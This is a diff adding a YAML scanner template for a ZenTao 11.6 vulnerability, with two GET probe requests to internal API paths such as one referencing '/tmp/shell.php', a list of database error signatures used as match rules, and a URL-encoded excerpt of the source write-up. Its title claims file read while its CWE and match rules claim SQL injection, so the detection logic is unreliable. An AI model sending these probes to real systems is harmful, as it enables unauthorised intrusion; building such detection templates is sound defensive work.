@@ -1,0 +1,87 @@
+Id:
+VulnIde: 'vuln-Tss-3578'
+Name: '禅道 11.6版本 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api-getModel-editor-save-file?Path=/tmp/shell.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/api-getModel-api-getMethod-file?Path=/tmp/shell/1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】禅道 11.6版本 任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="118301b38c0756efad90a8e04cbecca3"%3E禅道 11.6版本 任意文件读取漏洞%3C/h1%3E%3Ch2 data-lake-id="664982e9b4a5e7c86cff73115d4b3b99"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="d7d1f4b8e35aa632335c81fc943daaed"%3E禅道 11.6 版本中对用户接口调用权限过滤不完善，导致调用接口执行SQL语句导致SQL注入%3C/p%3E%3Ch2 data-lake-id="c843852ecdf3a9281148168d365f68e0"%3E影响版本%3C/h2%3E%3Cp data-lake-id="0c65617e2272a6bd90eed8f96207ab9f"%3E%3Cem%3E%3C/em%3E Note%3C/p%3E%3Cp data-lake-id="8bd1b4b0aa94346b3f1330083544dee7"%3E禅道 11.6%3C/p%3E%3Ch2 data-lake-id="d3501c88479df9da6ee211d390e818b6"%3E环境搭建%3C/h2%3E%3Cp data-lake-id="59a78d5d6301e2da9f803a56a1d90b5d"%3E这里使用docker环境搭建%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Edocker run --name zentao_v11.6 -p 8084:80 -v /u01/zentao/www:/app/zentaopms -v /u01/zentao/data:/var/lib/mysql -e MYSQL_ROOT_PASSWORD=123456 -d docker.io/yunwisdom/zentao:v11.6%3C/pre%3E%3Cp data-lake-id="f94076aef83feb535d59665b2b6d8ec1"%3E访问 %3Cstrong%3E%3Ca href="http://xxx.xxx.xxx.xxx:8084/" target="_blank"%3Ehttp://xxx.xxx.xxx.xxx:8084%3C/a%3E%3C/strong%3E 按步骤安装即可%
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-1197）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=101197
+  http://xxx.xxx.xxx.xxx:8084%3C/a%3E%3C/strong%3E
+  https://github.com/PeiQi0
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道 11.6版本 任意文件读取漏洞
+    Description: |
+      【语料描述】禅道 11.6版本 任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="118301b38c0756efad90a8e04cbecca3"%3E禅道 11.6版本 任意文件读取漏洞%3C/h1%3E%3Ch2 data-lake-id="664982e9b4a5e7c86cff73115d4b3b99"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="d7d1f4b8e35aa632335c81fc943daaed"%3E禅道 11.6 版本中对用户接口调用权限过滤不完善，导致调用接口执行SQL语句导致SQL注入%3C/p%3E%3Ch2 data-lake-id="c843852ecdf3a9281148168d365f68e0"%3E影响版本%3C/h2%3E%3Cp data-lake-id="0c65617e2272a6bd90eed8f96207ab9f"%3E%3Cem%3E%3C/em%3E Note%3C/p%3E%3Cp data-lake-id="8bd1b4b0aa94346b3f1330083544dee7"%3E禅道 11.6%3C/p%3E%3Ch2 data-lake-id="d3501c88479df9da6ee211d390e818b6"%3E环境搭建%3C/h2%3E%3Cp data-lake-id="59a78d5d6301e2da9f803a56a1d90b5d"%3E这里使用docker环境搭建%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Edocker run --name zentao_v11.6 -p 8084:80 -v /u01/zentao/www:/app/zentaopms -v /u01/zentao/data:/var/lib/mysql -e MYSQL_ROOT_PASSWORD=123456 -d docker.io/yunwisdom/zentao:v11.6%3C/pre%3E%3Cp data-lake-id="f94076aef83feb535d59665b2b6d8ec1"%3E访问 %3Cstrong%3E%3Ca href="http://xxx.xxx.xxx.xxx:8084/" target="_blank"%3Ehttp://xxx.xxx.xxx.xxx:8084%3C/a%3E%3C/strong%3E 按步骤安装即可%
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-1197）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-1197)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-1197). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
